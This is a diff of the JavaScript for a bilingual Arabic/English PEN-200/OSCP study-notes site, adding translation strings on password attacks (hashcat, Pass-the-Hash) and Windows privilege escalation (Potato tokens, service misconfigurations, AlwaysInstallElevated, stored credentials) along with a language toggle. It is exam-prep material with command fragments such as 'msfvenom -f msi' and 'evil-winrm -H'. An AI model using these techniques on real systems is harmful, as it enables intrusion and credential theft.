+  var I18N = {"ar": {"ui.title": "ملاحظات نوري · PEN-200 / OSCP", "ui.modules": "☰ الموديولات", "ui.brand_sub": "ملاحظات نوري · مذاكرة مركّزة للامتحان", "ui.soon_title": "قريبًا", "ui.soon_body": "لم نضف هذا الموديول بعد. المتاح حاليًا: الموديولان 16 و 17.", "ui.footer_playbook": "playbook نوري: <a href=\"https://nufe.app\" rel=\"noopener\" target=\"_blank\">nufe.app</a>", "ui.footer_note": "PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.", "m16.el0": "<span class=\"mnum\">16 ·</span> Password Attacks · هجمات الباسورد", "m16.el1": "خلاصة مركّزة: كيف تفرّق بين عوائل هجمات الباسورد، تكسر الهاشات بـ hashcat، وتدخل بالهاش مباشرة في ويندوز (Pass-the-Hash).", "m16.el2": "1 · الفكرة العامة", "m16.el3": "هجمات الباسورد تنقسم إلى <strong>3 عوائل</strong> لا بد أن تفرّق بينها، لأن لكل عائلة أدواتها وظروفها ومخاطرها. الخطأ الشائع أن تخلط بينها، فتضيّع وقتًا أو تقفل حسابًا في الامتحان.", "m16.box4": "<span class=\"tag\">القاعدة الذهبية</span>\n        عالج الـ<code>hash</code> أوفلاين (offline) <strong>قبل</strong> أي هجوم أونلاين، لأن الأونلاين يقفل الحساب (lockout) أو يوقفك ويكشفك.", "m16.el5": "2 · العوائل الثلاث لهجمات الباسورد", "m16.el6": "أ) هجمات الشبكة أو الأونلاين (Network / Online)", "m16.el7": "تجريب كلمات سر على <strong>خدمة شغّالة</strong> مثل SSH, RDP, FTP, SMB, HTTP. هذا النوع <strong>بطيء، صاخب (noisy)، وخطر lockout</strong>.", "m16.el8": "<code>-t 4</code> يقلّل عدد المحاولات المتوازية حتى <strong>تتجنّب القفل</strong>.", "m16.el9": "ب) كسر الباسورد أوفلاين (Password Cracking)", "m16.el10": "تمسك الـ<code>hash</code> وتكسره على <strong>جهازك أنت</strong>، أسرع بكثير وأهدأ (لا يلمس الخدمة). الأدوات: <span class=\"pill\">hashcat</span><span class=\"pill\">john</span>", "m16.el11": "ج) بناء الـ wordlists", "m16.el12": "نص المعركة قائمة كلمات ذكية. <code>cewl</code> يبني قائمة من كلمات الموقع نفسه:", "m16.el13": "<code>-d</code> عمق الزحف، <code>-m</code> أقل طول للكلمة.", "m16.el14": "3 · Password Cracking بـ hashcat", "m16.li_intro15": "<strong>حدّد نوع الهاش</strong>، وهو الأهم: غلط النوع يعني أنه لا ينكسر أبدًا.", "m16.cell16": "الوضع", "m16.cell17": "النوع", "m16.cell18": "ملاحظة", "m16.cell19": "هاش ويندوز", "m16.cell20": "لينكس <code>$6$</code>", "m16.cell21": "من الشبكة أو relay", "m16.li22": "<strong>وضع الهجوم (attack mode):</strong> <code>-a 0</code> wordlist · <code>-a 3</code> brute-force / mask.", "m16.li23": "<strong>شغّله مع rules</strong> لتوليد تنويعات.", "m16.el24": "الأمر النموذجي:", "m16.box25": "<span class=\"tag\">best64.rule</span>\n        يولّد تنويعات ذكية للكلمة (<code>Password</code> → <code>P@ssw0rd</code>)، فيكبّر فرص الكسر دون أن تكبّر الـwordlist.", "m16.el26": "<strong>لمعرفة نوع الهاش:</strong> <code>hashid</code> أو <code>hash-identifier</code>، ومن <strong>شكل الهاش نفسه والبادئة (prefix)</strong>.", "m16.el27": "4 · هاشات لينكس", "m16.el28": "تعرف النوع من <strong>بادئة</strong> السطر في <code>/etc/shadow</code>:", "m16.cell29": "البادئة", "m16.cell30": "النوع", "m16.cell31": "ملاحظة", "m16.cell32": "الأشيع", "m16.cell33": "قديم", "m16.cell34": "أصعب بكثير", "m16.el35": "دمج <code>passwd</code> + <code>shadow</code>:", "m16.box36": "<span class=\"tag\">متى تستخدم unshadow</span>\n        أصلًا لـ <code>john</code>. الـ<code>hashcat</code> يكسر من <code>shadow</code> مباشرة، لكن <code>unshadow</code> يفيد لأنه <strong>يربط المستخدم بالهاش</strong>، فتعرف هاش أي مستخدم كسرت.", "m16.el37": "5 · هجمات ويندوز و Pass-the-Hash", "m16.box38": "<span class=\"tag\">أهم فكرة في الموديول</span>\n        لا يلزم أن تكسر الباسورد حتى تدخل، <strong>الهاش يكفي</strong> (Pass-the-Hash).", "m16.el39": "استخراج NTLM", "m16.el40": "شكل هاش NTLM: <code>LMhash:NThash</code>، والمهم جزء <strong>NT</strong>.", "m16.el41": "لاحظ الفراغ قبل النقطتين <code>:$hash</code>، لأن جزء <strong>LM غالبًا غير مهم</strong> فنتركه فارغًا.", "m16.box42": "<span class=\"tag\">تنبيه NetNTLMv2</span>\n<strong>NetNTLMv2 لا ينفع معه PtH</strong>، فلا بد أن تكسره بـ <code>hashcat -m 5600</code> أو تعمل <code>relay</code>.", "m16.el43": "6 · نقاط الامتحان والخلاصة", "m16.box44": "<span class=\"tag\">المسار السريع</span>\n        امسك الهاش ← لو <strong>NTLM</strong> استخدمه مباشرة (PtH) ← لو <strong>crypt / NetNTLMv2</strong> اكسره بـ <code>hashcat</code>.", "m16.li45": "<strong>الدخول بالهاش مباشرة أسرع من الكسر</strong>، لأن أغلب أدوات <code>impacket</code> و<code>evil-winrm</code> تدعم الهاش، ويمكنك كسره لاحقًا إذا احتجت.", "m16.li46": "الكسر خيار <strong>احتياطي</strong> إذا احتجت الباسورد نفسه (مثلًا لإعادة استخدامه، password reuse).", "m16.li47": "<strong>عالج offline قبل online</strong> دائمًا: تتجنّب القفل والضجيج.", "m16.cell48": "عندك", "m16.cell49": "الإجراء", "m16.cell50": "PtH مباشرة (<code>evil-winrm -H</code> / <code>wmiexec -hashes</code>)", "m16.cell51": "<code>hashcat -m 5600</code> أو relay", "m16.cell52": "لينكس <code>$6$</code>", "m16.cell53": "تريد الباسورد الأصلي", "m16.cell54": "اكسره (reuse على خدمات أخرى)", "m17.el55": "<span class=\"mnum\">17 ·</span> Windows Privilege Escalation · تصعيد صلاحيات ويندوز", "m17.el56": "خلاصة مركّزة: كيف ترفع صلاحيتك من مستخدم عادي إلى SYSTEM على ويندوز، بترتيب عملي يبدأ بالتعداد وينتهي بـKernel Exploits كحل أخير.", "m17.el57": "1 · Enumeration · التعداد", "m17.el58": "أول خطوة بعد أي شِل: اعرف <strong>من أنت، وماذا تملك، وما إصدار النظام</strong>. بدون تعداد واضح تضيّع وقتًا على مسارات خاطئة.", "m17.box59": "<span class=\"tag\">لماذا whoami /priv؟</span> يظهر ما تستطيع فعله. <strong>مصادر:</strong> <a href=\"https://lolbas-project.github.io/\" target=\"_blank\" rel=\"noopener\">LOLBAS</a>، <a href=\"https://github.com/gtworek/Priv2Admin\" target=\"_blank\" rel=\"noopener\">Priv2Admin</a>، <a href=\"https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens\" target=\"_blank\" rel=\"noopener\">HackTricks Windows Privileges</a> توضّح كيف تستغل كل صلاحية.", "m17.el60": "أدوات التعداد الآلي تختصر العمل:", "m17.el61": "ابحث أيضًا عن بيانات محفوظة (انظر القسم 5).", "m17.el62": "2 · SeImpersonate / Potato family", "m17.el63": "عائلة Potato تعمل إذا كانت <code>SeImpersonatePrivilege</code> أو <code>SeAssignPrimaryTokenPrivilege</code> مفعّلة. الفكرة: سرقة أو انتحال توكن SYSTEM.", "m17.box64": "<span class=\"tag\">مرجع الـbuild</span>\n<code>9600</code> = 2012R2 · <code>14393</code> = Server 2016 · <code>17763</code> = Server 2019", "m17.cell65": "الأداة", "m17.cell66": "الشرط", "m17.cell67": "العلم", "m17.cell68": "build ≥ 14393 + spooler شغّال", "m17.cell69": "build ≥ 17763 (يحتاج socat على 135)", "m17.cell70": "أي نسخة (تقنية تلقائية)", "m17.cell71": "build ≥ 17763 (عمليًا من 2016+)", "m17.cell72": "قديم < 2016", "m17.el73": "قرار Server 2019 / 2022 (build ≥ 17763)", "m17.li74": "<strong>PrintSpoofer أولًا</strong> إذا كانت خدمة Print Spooler شغّالة — أنظف وأسرع.", "m17.li75": "<strong>GodPotato</strong> إذا الـspooler مقفّل (شائع على DC بعد PrintNightmare) وفيه .NET — الأكثر موثوقية من 2012R2 إلى 2022؛ ابدأ به إذا احتَرت.", "m17.li76": "<strong>RoguePotato</strong> احتياطي؛ يحتاج redirector بـsocat على بورت 135 من كالي.", "m17.box77": "<span class=\"tag\">القرار ليس الـbuild وحده</span>\n        انظر أيضًا <strong>أي خدمة متاحة</strong> على الجهاز.", "m17.el78": "أمثلة أوامر (payload الـPowerShell يُحوَّل إلى UTF-16LE base64 لـ<code>-enc</code>):", "m17.el79": "3 · Service Misconfigurations · سوء إعداد الخدمات", "m17.el80": "خدمات ويندوز غالبًا تعمل بصلاحية <strong>SYSTEM</strong>. إذا سيطرت على أي جزء من الخدمة (الملف، المسار، أو الإعدادات)، تنفّذ كودًا كـSYSTEM. هذا أهم قسم بعد Potato في الـOSCP.", "m17.el81": "إذا ملكت صلاحية تعديل إعداد الخدمة، غيّر الـbinary الذي تشغّله:", "m17.el82": "إذا مسار الخدمة فيه مسافات وبدون علامات اقتباس، ويندوز يجرّب كل مقطع مقطوع + <code>.exe</code> بالترتيب:", "m17.box83": "<span class=\"tag\">قاعدة التسمية</span>\n        اسم الملف الخبيث = <strong>المقطع المقطوع + .exe</strong> (ليس اسم الخدمة)، ويجب أن تملك <strong>write</strong> على المجلد الذي يقع فيه هذا المرشّح.", "m17.el84": "إعادة تشغيل الخدمة أفضل من إعادة الجهاز كاملًا:", "m17.el85": "إعداد الخدمة سليم، لكنك تستطيع الكتابة فوق ملف الـexe نفسه ← استبدله بحمولة خبيثة.", "m17.el86": "إذا ملكت write على مفتاح الخدمة في الريجستري، عدّل <code>ImagePath</code> مباشرة:", "m17.el87": "إذا الخدمة تبحث عن DLL ولا تجده، أو تستطيع الكتابة في مجلد يأتي أولًا في ترتيب البحث ← ضع DLL خبيثًا بنفس الاسم. استخدم Procmon وابحث عن <code>NAME NOT FOUND</code>.", "m17.el88": "3.6 أدوات الكشف ونصيحة الثبات", "m17.box89": "<span class=\"tag\">ثبات الامتحان</span>\n        بعد حصولك على SYSTEM، أعد الخدمة إلى حالتها الأصلية إن استطعت، حتى لا تخرب الجهاز وتخسر نقاطًا.", "m17.el90": "4 · AlwaysInstallElevated", "m17.el91": "سوء إعداد في Group Policy يسمح لأي مستخدم بتثبيت حزمة <code>.msi</code> بصلاحية <strong>SYSTEM</strong>. الشرط الحاسم: المفتاحان معًا = <code>0x1</code> (HKCU <strong>و</strong> HKLM). إذا نقص أحدهما أو كان صفرًا، الاستغلال لا يعمل.", "m17.li92": "<strong>HKLM</strong> = Local Machine، إعداد على مستوى الجهاز كامل (كل المستخدمين).", "m17.li93": "<strong>HKCU</strong> = Current User، إعداد للمستخدم الحالي فقط.", "m17.el94": "الاستغلال:", "m17.el95": "<code>/quiet /qn</code> = بدون واجهة، و<code>/i</code> = install. الـMSI ينفّذ كـSYSTEM.", "m17.el96": "بدائل جانبية مفيدة", "m17.box97": "<span class=\"tag\">الكشف</span>\n        PowerUp يكشفه تلقائيًا عبر <code>Invoke-AllChecks</code> تحت <code>[*] Checking for AlwaysInstallElevated</code>.", "m17.el98": "5 · Stored Credentials & Autologon", "m17.el99": "قسم مربح: كثيرًا ما يعطيك باسووردًا جاهزًا بلا أي exploit.", "m17.box100": "<span class=\"tag\">نقطة يغفلها كثيرون</span>\n<code>/savecred</code> يجعل <code>runas</code> يستخدم الـcredential المحفوظ في Credential Manager دون أن يسألك الباسورد — فتنفّذ بصلاحية Administrator وأنت لا تعرف كلمة المرور.", "m17.el101": "5.2 Autologon في الريجستري", "m17.el102": "<code>DefaultPassword</code> يظهر أحيانًا كنص واضح (plaintext):", "m17.el103": "باسورد التثبيت قد يكون base64 داخل الملفات:", "m17.el104": "5.5 بحث عام وبيانات التطبيقات", "m17.el105": "ابحث أيضًا في المتصفحات وPuTTY وغيرها. <strong>winPEAS</strong> يخرج معظم هذا تلقائيًا.", "m17.el106": "6 · Kernel Exploits · حل أخير", "m17.box107": "<span class=\"tag\">آخر حل دائمًا</span>\n        استغلال الكيرنل قد يسبب <strong>BSOD / كراش</strong> للجهاز وتخسر نقاط الامتحان. جرّبه فقط بعد استنفاد الخدمات والبيانات وAlwaysInstallElevated.", "m17.li108": "<strong>MS10-015 / MS11-046</strong> للأنظمة القديمة", "m17.li109": "<strong>PrintNightmare (CVE-2021-1675)</strong> للأحدث", "m17.box110": "<span class=\"tag\">نصائح أمان</span>\n        طابق معمارية الـexploit (x86/x64)، وفضّل binary جاهزًا مصرَّفًا بدل التصريف على الهدف، ولا تشغّله إلا إذا فشلت الطرق النظيفة.", "m17.el111": "7 · خلاصة المسار", "m17.box112": "<span class=\"tag\">ترتيب عملي للامتحان</span>\n        تعداد → SeImpersonate/Potato → سوء إعداد الخدمات → AlwaysInstallElevated → بيانات محفوظة → Kernel (أخيرًا).", "m17.cell113": "عندك", "m17.cell114": "الإجراء", "m17.cell115": "PrintSpoofer / GodPotato حسب الـbuild والخدمة", "m17.cell116": "خدمة قابلة للتعديل / unquoted", "m17.cell117": "<code>sc config</code> أو إسقاط exe بالمقطع المقطوع", "m17.cell118": "AlwaysInstallElevated = 0x1 في المفتاحين", "m17.cell119": "<code>msfvenom -f msi</code> + <code>msiexec</code> (أو Write-UserAddMSI)", "m17.cell120": "<code>cmdkey /list</code> يعرض Admin", "m17.cell121": "لا شيء مما سبق", "m17.cell122": "<code>systeminfo</code> → wesng → kernel exploit بحذر", "m17.li_intro_k1": "<strong>اجمع معلومات النظام والتحديثات:</strong>", "m17.li_intro_k2": "<strong>طابقها مع exploit معروف:</strong>", "m17.li_intro_k3": "<strong>أمثلة مشهورة في الـOSCP:</strong>", "m17.li_intro_k4": "<strong>نفّذ:</strong>", "ui.copy": "نسخ", "ui.copied": "نُسخ ✓", "ui.soon_badge": "قريبًا", "ui.lang_to_en": "EN", "ui.lang_to_ar": "ع", "m17.h3_cmdkey": "5.1 cmdkey / Credential Manager", "m17.h3_unattend": "5.3 Unattend / Sysprep", "m17.h3_pshist": "5.4 PowerShell History"}, "en": {"ui.title": "Nori's Notes · PEN-200 / OSCP", "ui.modules": "☰ Modules", "ui.brand_sub": "Nori's notes · focused exam revision", "ui.soon_title": "Coming soon", "ui.soon_body": "This module is not added yet. Available now: modules 16 and 17.", "ui.footer_playbook": "Nori's playbook: <a href=\"https://nufe.app\" rel=\"noopener\" target=\"_blank\">nufe.app</a>", "ui.footer_note": "PEN-200 / OSCP study notes · Modules 16 and 17 available · more modules coming soon.", "ui.copy": "Copy", "ui.copied": "Copied ✓", "ui.soon_badge": "soon", "ui.lang_to_en": "EN", "ui.lang_to_ar": "ع", "m16.el0": "<span class=\"mnum\">16 ·</span> Password Attacks", "m16.el1": "Focused summary: how to tell password-attack families apart, crack hashes with hashcat, and authenticate with a Windows hash directly (Pass-the-Hash).", "m16.el2": "1 · Core idea", "m16.el3": "Password attacks fall into <strong>3 families</strong> you must tell apart — each has its own tools, conditions, and risks. Mixing them up wastes time or locks an account in the exam.", "m16.box4": "<span class=\"tag\">Golden rule</span> Handle the <code>hash</code> offline <strong>before</strong> any online attack — online attempts can lock the account, stop you, or get you noticed.", "m16.el5": "2 · The three password-attack families", "m16.el6": "A) Network / Online attacks", "m16.el7": "Trying passwords against a <strong>live service</strong> such as SSH, RDP, FTP, SMB, HTTP. This type is <strong>slow, noisy, and lockout-prone</strong>.", "m16.el8": "<code>-t 4</code> lowers parallel attempts so you <strong>avoid lockouts</strong>.", "m16.el9": "B) Offline password cracking", "m16.el10": "Take the <code>hash</code> and crack it on <strong>your own machine</strong> — much faster and quieter (does not touch the service). Tools: <span class=\"pill\">hashcat</span><span class=\"pill\">john</span>", "m16.el11": "C) Building wordlists", "m16.el12": "A smart wordlist is half the battle. <code>cewl</code> builds one from the site's own words:", "m16.el13": "<code>-d</code> crawl depth, <code>-m</code> minimum word length.", "m16.el14": "3 · Password cracking with hashcat", "m16.li_intro15": "<strong>Identify the hash type</strong> — the most important step: the wrong type never cracks.", "m16.cell16": "Mode", "m16.cell17": "Type", "m16.cell18": "Note", "m16.cell19": "Windows hash", "m16.cell20": "Linux <code>$6$</code>", "m16.cell21": "From the network or a relay", "m16.li22": "<strong>Attack mode:</strong> <code>-a 0</code> wordlist · <code>-a 3</code> brute-force / mask.", "m16.li23": "<strong>Run it with rules</strong> to generate variants.", "m16.el24": "Typical command:", "m16.box25": "<span class=\"tag\">best64.rule</span> Generates smart variants of a word (<code>Password</code> → <code>P@ssw0rd</code>), boosting crack odds without growing the wordlist.", "m16.el26": "<strong>To identify a hash:</strong> <code>hashid</code> or <code>hash-identifier</code>, and from the <strong>hash shape and prefix</strong> itself.", "m16.el27": "4 · Linux hashes", "m16.el28": "Tell the type from the line <strong>prefix</strong> in <code>/etc/shadow</code>:", "m16.cell29": "Prefix", "m16.cell30": "Type", "m16.cell31": "Note", "m16.cell32": "Most common", "m16.cell33": "Legacy", "m16.cell34": "Much harder", "m16.el35": "Merge <code>passwd</code> + <code>shadow</code>:", "m16.box36": "<span class=\"tag\">When to use unshadow</span> Originally for <code>john</code>. <code>hashcat</code> can crack from <code>shadow</code> directly, but <code>unshadow</code> helps because it <strong>ties the user to the hash</strong>, so you know whose hash you cracked.", "m16.el37": "5 · Windows attacks &amp; Pass-the-Hash", "m16.box38": "<span class=\"tag\">Key idea of the module</span> You do not need to crack the password to get in — <strong>the hash is enough</strong> (Pass-the-Hash).", "m16.el39": "Extracting NTLM", "m16.el40": "NTLM hash form: <code>LMhash:NThash</code>; the important part is <strong>NT</strong>.", "m16.el41": "Note the blank before the colon in <code>:$hash</code> — the <strong>LM part is usually irrelevant</strong>, so leave it empty.", "m16.box42": "<span class=\"tag\">NetNTLMv2 warning</span> <strong>NetNTLMv2 cannot be used for PtH</strong> — crack it with <code>hashcat -m 5600</code> or run a <code>relay</code>.", "m16.el43": "6 · Exam points &amp; summary", "m16.box44": "<span class=\"tag\">Fast path</span> Grab the hash ← if <strong>NTLM</strong>, use it directly (PtH) ← if <strong>crypt / NetNTLMv2</strong>, crack it with <code>hashcat</code>.", "m16.li45": "<strong>Passing the hash is faster than cracking</strong> — most <code>impacket</code> and <code>evil-winrm</code> tools accept the hash, and you can crack later if you still need the password.", "m16.li46": "Cracking is a <strong>backup</strong> when you need the actual password (e.g. password reuse).", "m16.li47": "<strong>Prefer offline before online</strong> always: avoid lockouts and noise.", "m16.cell48": "You have", "m16.cell49": "Action", "m16.cell50": "PtH directly (<code>evil-winrm -H</code> / <code>wmiexec -hashes</code>)", "m16.cell51": "<code>hashcat -m 5600</code> or relay", "m16.cell52": "Linux <code>$6$</code>", "m16.cell53": "You need the original password", "m16.cell54": "Crack it (reuse on other services)", "m17.el55": "<span class=\"mnum\">17 ·</span> Windows Privilege Escalation", "m17.el56": "Focused summary: how to raise your privileges from a normal user to SYSTEM on Windows, in a practical order that starts with enumeration and ends with kernel exploits as a last resort.", "m17.el57": "1 · Enumeration", "m17.el58": "First step after any shell: know <strong>who you are, what you have, and which OS build</strong>. Without clear enumeration you waste time on the wrong paths.", "m17.box59": "<span class=\"tag\">Why whoami /priv?</span> It shows what you can do. <strong>Sources:</strong> <a href=\"https://lolbas-project.github.io/\" target=\"_blank\" rel=\"noopener\">LOLBAS</a>, <a href=\"https://github.com/gtworek/Priv2Admin\" target=\"_blank\" rel=\"noopener\">Priv2Admin</a>, <a href=\"https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens\" target=\"_blank\" rel=\"noopener\">HackTricks Windows Privileges</a> explain how to abuse each privilege.", "m17.el60": "Automated enum tools cut the work short:", "m17.el61": "Also hunt for stored credentials (see section 5).", "m17.el62": "2 · SeImpersonate / Potato family", "m17.el63": "The Potato family works when <code>SeImpersonatePrivilege</code> or <code>SeAssignPrimaryTokenPrivilege</code> is enabled. Idea: steal or impersonate a SYSTEM token.", "m17.box64": "<span class=\"tag\">Build reference</span> <code>9600</code> = 2012R2 · <code>14393</code> = Server 2016 · <code>17763</code> = Server 2019", "m17.cell65": "Tool", "m17.cell66": "Condition", "m17.cell67": "Flag", "m17.cell68": "build ≥ 14393 + spooler running", "m17.cell69": "build ≥ 17763 (needs socat on 135)", "m17.cell70": "Any version (auto technique)", "m17.cell71": "build ≥ 17763 (practically 2016+)", "m17.cell72": "Legacy &lt; 2016", "m17.el73": "Decision for Server 2019 / 2022 (build ≥ 17763)", "m17.li74": "<strong>PrintSpoofer first</strong> if the Print Spooler service is running — cleanest and fastest.", "m17.li75": "<strong>GodPotato</strong> if the spooler is disabled (common on DCs after PrintNightmare) and .NET is present — most reliable from 2012R2 through 2022; start here if you are unsure.", "m17.li76": "<strong>RoguePotato</strong> as a backup; needs a socat redirector on port 135 from Kali.", "m17.box77": "<span class=\"tag\">Not build number alone</span> Also check <strong>which service is available</strong> on the host.", "m17.el78": "Example commands (PowerShell payload converted to UTF-16LE base64 for <code>-enc</code>):", "m17.el79": "3 · Service Misconfigurations", "m17.el80": "Windows services often run as <strong>SYSTEM</strong>. If you control any part of the service (binary, path, or config), you execute code as SYSTEM. This is the most important section after Potato in OSCP.", "m17.el81": "If you can change the service configuration, point it at your binary:", "m17.el82": "If the service path has spaces and no quotes, Windows tries each truncated segment + <code>.exe</code> in order:", "m17.box83": "<span class=\"tag\">Naming rule</span> The malicious filename = <strong>the truncated segment + .exe</strong> (not the service name), and you must have <strong>write</strong> on the folder where that candidate lands.", "m17.el84": "Restarting the service beats rebooting the whole machine:", "m17.el85": "The service config is fine, but you can overwrite the exe itself ← replace it with a malicious payload.", "m17.el86": "If you have write on the service registry key, change <code>ImagePath</code> directly:", "m17.el87": "If the service looks for a DLL and cannot find it, or you can write to a folder that comes first in the search order ← drop a malicious DLL with the same name.", "m17.el88": "3.6 Detection tools &amp; stability tip", "m17.box89": "<span class=\"tag\">Exam stability</span> After you get SYSTEM, restore the service to its original state if you can — so you do not break the box and lose points.", "m17.el90": "4 · AlwaysInstallElevated", "m17.el91": "A Group Policy misconfiguration that lets any user install an <code>.msi</code> as <strong>SYSTEM</strong>. Critical rule: both keys must be <code>0x1</code> (HKCU <strong>and</strong> HKLM). If either is missing or zero, the exploit fails.", "m17.li92": "<strong>HKLM</strong> = Local Machine — a machine-wide setting (all users).", "m17.li93": "<strong>HKCU</strong> = Current User — setting for the current user only.", "m17.el94": "Exploitation:", "m17.el95": "<code>/quiet /qn</code> = no UI, and <code>/i</code> = install. The MSI runs as SYSTEM.", "m17.el96": "Useful side options", "m17.box97": "<span class=\"tag\">Detection</span> PowerUp finds it automatically via <code>Invoke-AllChecks</code> under <code>[*] Checking for AlwaysInstallElevated</code>.", "m17.el98": "5 · Stored Credentials &amp; Autologon", "m17.el99": "A high-value section: it often hands you a ready password with no exploit at all.", "m17.box100": "<span class=\"tag\">Easy to miss</span> <code>/savecred</code> makes <code>runas</code> use the credential stored in Credential Manager without asking for the password — so you run as Administrator without knowing the password.", "m17.el101": "5.2 Autologon in the registry", "m17.el102": "<code>DefaultPassword</code> sometimes appears in plaintext:", "m17.el103": "The install password may be base64 inside these files:", "m17.el104": "5.5 Broad search &amp; app data", "m17.el105": "Also check browsers, PuTTY, and similar apps. <strong>winPEAS</strong> dumps most of this automatically.", "m17.el106": "6 · Kernel Exploits · last resort", "m17.box107": "<span class=\"tag\">Always last resort</span> A kernel exploit can <strong>BSOD / crash</strong> the host and cost exam points. Try it only after services, credentials, and AlwaysInstallElevated are exhausted.", "m17.li108": "<strong>MS10-015 / MS11-046</strong> for older systems", "m17.li109": "<strong>PrintNightmare (CVE-2021-1675)</strong> for newer ones", "m17.box110": "<span class=\"tag\">Safety tips</span> Match exploit architecture (x86/x64), prefer a ready compiled binary over compiling on the target, and run it only after clean methods fail.", "m17.el111": "7 · Path summary", "m17.box112": "<span class=\"tag\">Practical exam order</span> Enum → SeImpersonate/Potato → service misconfigs → AlwaysInstallElevated → stored creds → Kernel (last).", "m17.cell113": "You have", "m17.cell114": "Action", "m17.cell115": "PrintSpoofer / GodPotato based on build and available service", "m17.cell116": "Writable / unquoted service", "m17.cell117": "<code>sc config</code> or drop exe on the truncated segment", "m17.cell118": "AlwaysInstallElevated = 0x1 in both keys", "m17.cell119": "<code>msfvenom -f msi</code> + <code>msiexec</code> (or Write-UserAddMSI)", "m17.cell120": "<code>cmdkey /list</code> shows Admin", "m17.cell121": "None of the above", "m17.cell122": "<code>systeminfo</code> → wesng → kernel exploit carefully", "m17.li_intro_k1": "<strong>Collect system and patch info:</strong>", "m17.li_intro_k2": "<strong>Match it to a known exploit:</strong>", "m17.li_intro_k3": "<strong>Common OSCP examples:</strong>", "m17.li_intro_k4": "<strong>Execute:</strong>", "m17.h3_cmdkey": "5.1 cmdkey / Credential Manager", "m17.h3_unattend": "5.3 Unattend / Sysprep", "m17.h3_pshist": "5.4 PowerShell History"}};
+
+  var M16_SUBS_I18N={
+    ar:[["m16-idea","الفكرة العامة"],["m16-families","العوائل الثلاث لهجمات الباسورد"],["m16-hashcat","Password Cracking بـ hashcat"],["m16-linux","هاشات لينكس"],["m16-windows","هجمات ويندوز و Pass-the-Hash"],["m16-exam","نقاط الامتحان والخلاصة"]],
+    en:[["m16-idea","Core idea"],["m16-families","The three password-attack families"],["m16-hashcat","Password cracking with hashcat"],["m16-linux","Linux hashes"],["m16-windows","Windows attacks & Pass-the-Hash"],["m16-exam","Exam points & summary"]]
+  };
+  var M17_SUBS_I18N={
+    ar:[["m17-enum","Enumeration · التعداد"],["m17-potato","SeImpersonate / Potato"],["m17-svc","Service Misconfigurations"],["m17-aie","AlwaysInstallElevated"],["m17-creds","Stored Credentials & Autologon"],["m17-kernel","Kernel Exploits"],["m17-exam","خلاصة المسار"]],
+    en:[["m17-enum","Enumeration"],["m17-potato","SeImpersonate / Potato"],["m17-svc","Service Misconfigurations"],["m17-aie","AlwaysInstallElevated"],["m17-creds","Stored Credentials & Autologon"],["m17-kernel","Kernel Exploits"],["m17-exam","Path summary"]]
+  };
+
   var MODULES=[
     "Copyright","General Course Information","Introduction To Cybersecurity",
     "Effective Learning Strategies","Report Writing for Penetration Testers",
@@ -546,24 +502,52 @@ C:\Users\Public\exploit.exe</code></pre></div>
     "Enumerating AWS Cloud Infrastructure","Attacking AWS Cloud Infrastructure",
     "Assembling the Pieces"
   ];
-  var M16_SUBS=[
-    ["m16-idea","الفكرة العامة"],
-    ["m16-families","العوائل الثلاث لهجمات الباسورد"],
-    ["m16-hashcat","Password Cracking بـ hashcat"],
-    ["m16-linux","هاشات لينكس"],
-    ["m16-windows","هجمات ويندوز و Pass-the-Hash"],
-    ["m16-exam","نقاط الامتحان والخلاصة"]
-  ];
-  var M17_SUBS=[
-    ["m17-enum","Enumeration · التعداد"],
-    ["m17-potato","SeImpersonate / Potato"],
-    ["m17-svc","Service Misconfigurations"],
-    ["m17-aie","AlwaysInstallElevated"],
-    ["m17-creds","Stored Credentials & Autologon"],
-    ["m17-kernel","Kernel Exploits"],
-    ["m17-exam","خلاصة المسار"]
-  ];
-  var FILLED={16:M16_SUBS,17:M17_SUBS};
+  function currentSubs(lang){
+    return {16: M16_SUBS_I18N[lang], 17: M17_SUBS_I18N[lang]};
+  }
+  var FILLED = currentSubs('ar');
+
+  var currentLang = localStorage.getItem('pen200-lang') || 'ar';
+  if(currentLang !== 'ar' && currentLang !== 'en') currentLang = 'ar';
+
+  function applyLang(lang){
+    currentLang = lang;
+    localStorage.setItem('pen200-lang', lang);
+    document.documentElement.lang = lang;
+    document.documentElement.dir = (lang === 'ar') ? 'rtl' : 'ltr';
+    var dict = I18N[lang] || {};
+    document.querySelectorAll('[data-i18n]').forEach(function(el){
+      var key = el.getAttribute('data-i18n');
+      var val = dict[key];
+      if(val == null) return;
+      if(el.hasAttribute('data-i18n-html')) el.innerHTML = val;
+      else el.textContent = val;
+    });
+    var toggle = document.getElementById('langToggle');
+    if(toggle) toggle.textContent = (lang === 'ar') ? (dict['ui.lang_to_en']||'EN') : (dict['ui.lang_to_ar']||'ع');
+    // refresh subnav labels
+    FILLED = currentSubs(lang);
+    document.querySelectorAll('#navlist > li').forEach(function(li){
+      var a = li.querySelector(':scope > a');
+      var sp = li.querySelector(':scope > span.disabled');
+      var soon = li.querySelector('.soon');
+      if(soon) soon.textContent = dict['ui.soon_badge'] || soon.textContent;
+      var sub = li.querySelector('.subnav');
+      if(!sub) return;
+      var target = a && a.dataset.target;
+      if(!target) return;
+      var n = parseInt(target.replace('m',''),10);
+      var subs = FILLED[n] || [];
+      var links = sub.querySelectorAll('a');
+      subs.forEach(function(s, i){
+        if(links[i]) links[i].textContent = s[1];
+      });
+    });
+    // reset copy buttons label
+    document.querySelectorAll('.cmd .copy').forEach(function(btn){
+      if(!btn.classList.contains('done')) btn.textContent = dict['ui.copy'] || 'Copy';
+    });
+  }
 
   var nav=document.getElementById('navlist');
   MODULES.forEach(function(name,i){
@@ -587,7 +571,7 @@ C:\Users\Public\exploit.exe</code></pre></div>
     } else {
       var sp=document.createElement('span'); sp.className="disabled";
       var pad=(n<10?'0':'')+n;
-      sp.innerHTML='<span class="num">'+pad+'</span><span>'+name+'</span><span class="soon">قريبًا</span>';
+      sp.innerHTML='<span class="num">'+pad+'</span><span>'+name+'</span><span class="soon" data-i18n="ui.soon_badge">'+I18N[currentLang]['ui.soon_badge']+'</span>';
       li.appendChild(sp);
     }
     nav.appendChild(li);
@@ -626,20 +610,26 @@ C:\Users\Public\exploit.exe</code></pre></div>
     else if(h.indexOf('m16')===0){ showModule('m16'); if(h!=='m16'){ var el=document.getElementById(h); if(el) setTimeout(function(){el.scrollIntoView();},50);} }
   })();
 
-  document.querySelectorAll('.cmd .copy').forEach(function(btn){
-    btn.addEventListener('click',function(){
